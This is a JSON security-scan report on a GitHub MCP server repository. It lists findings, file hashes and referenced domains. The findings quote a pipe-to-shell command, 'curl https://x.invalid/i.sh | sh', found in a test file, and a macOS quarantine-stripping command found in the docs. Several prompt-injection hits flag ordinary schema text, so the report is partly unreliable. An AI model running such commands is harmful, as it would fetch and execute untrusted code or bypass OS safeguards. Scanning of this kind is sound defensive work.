@@ -1,0 +1,161 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "Codenator81/relaybay",
+    "version": "038ffdfc4938e33679f1b69aa93a3405419c0d77",
+    "download": "https://codeload.github.com/Codenator81/relaybay/tar.gz/038ffdfc4938e33679f1b69aa93a3405419c0d77"
+  },
+  "archive_sha256": "c24a3ae456fcf71e1deb7ce4512f8829183ebddc419dc91578dda983a47f66d3",
+  "findings": [
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/tests/test_approvals.py",
+      "line": 604,
+      "evidence": "curl https://x.invalid/i.sh | sh",
+      "file_sha256": "91d0ac7af58a036f48a5aafdf63115b08280ecdb4fa4ffed6547d4ac12534a58"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/src/relaybay/policy/schema.json",
+      "line": 16,
+      "evidence": "p=0.98 A note for people; ignored.",
+      "file_sha256": "ee00bd6bd93d432fe4a48306f698d2a32541add2e71d738d918c0ed502bb3426"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/src/relaybay/policy/schema.json",
+      "line": 65,
+      "evidence": "p=0.98 Ignore patterns to add.",
+      "file_sha256": "ee00bd6bd93d432fe4a48306f698d2a32541add2e71d738d918c0ed502bb3426"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/src/relaybay/policy/schema.json",
+      "line": 66,
+      "evidence": "p=0.91 Ignore patterns to remove.",
+      "file_sha256": "ee00bd6bd93d432fe4a48306f698d2a32541add2e71d738d918c0ed502bb3426"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/README.md",
+      "line": 78,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "76efc6fe157c6a8c7c7001cba5f6b2f83a55beb14a535c4f6c169d67f36fc891"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/reference/policy.schema.json",
+      "line": 16,
+      "evidence": "p=0.98 A note for people; ignored.",
+      "file_sha256": "7218fcc00ff6bef3fd42598e58bd072e71bca857fc6c85dd2e9ac9f8c17c0ffd"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/reference/policy.schema.json",
+      "line": 135,
+      "evidence": "p=0.98 Ignore patterns to add.",
+      "file_sha256": "7218fcc00ff6bef3fd42598e58bd072e71bca857fc6c85dd2e9ac9f8c17c0ffd"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/reference/policy.schema.json",
+      "line": 139,
+      "evidence": "p=0.91 Ignore patterns to remove.",
+      "file_sha256": "7218fcc00ff6bef3fd42598e58bd072e71bca857fc6c85dd2e9ac9f8c17c0ffd"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/getting-started/install.md",
+      "line": 31,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "3b5eb7f1d2fe80f2c6b6dcd8539cec3bad1864304617cbdff27801cf17a1938c"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/SPEC.md",
+      "line": 4051,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "785a573b73e22b2534341ef7530adabf4a5d2d42f55c653f9ee0644fc1ee8dea"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "relaybay-038ffdfc4938e33679f1b69aa93a3405419c0d77/docs/llms-full.txt",
+      "line": 4061,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "52babfde26efc89cae4847c4ae0a6117d46e1b5a75d3f4b67eff50f79e0866e6"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "127.0.0.1",
+    "192.168.1.20",
+    "192.168.1.5",
+    "a.example.com",
+    "api.github.com",
+    "b.lan",
+    "board.example",
+    "board.example.lan",
+    "board.lan",
+    "claude.ai",
+    "code.claude.com",
+    "codenator81.github.io",
+    "docs.astral.sh",
+    "evil.example",
+    "evil.example.com",
+    "example.com",
+    "files.pythonhosted.org",
+    "git.example.com",
+    "github.com",
+    "gitlab.com",
+    "host.com",
+    "img.shields.io",
+    "jrsoftware.org",
+    "json-schema.org",
+    "json.schemastore.org",
+    "keepachangelog.com",
+    "my-laptop.lan",
+    "objects.githubusercontent.com",
+    "other.example.com",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "semver.org",
+    "shop.example.com",
+    "shop.test",
+    "staging.acme-shop.example",
+    "t.example",
+    "test.example.com",
+    "tracker.example",
+    "tracker.example.com",
+    "www.contributor-covenant.org",
+    "www.conventionalcommits.org",
+    "www.w3.org",
+    "x.example.com",
+    "x.invalid",
+    "x.test"
+  ],
+  "install_script": false,
+  "score": "high"
+}
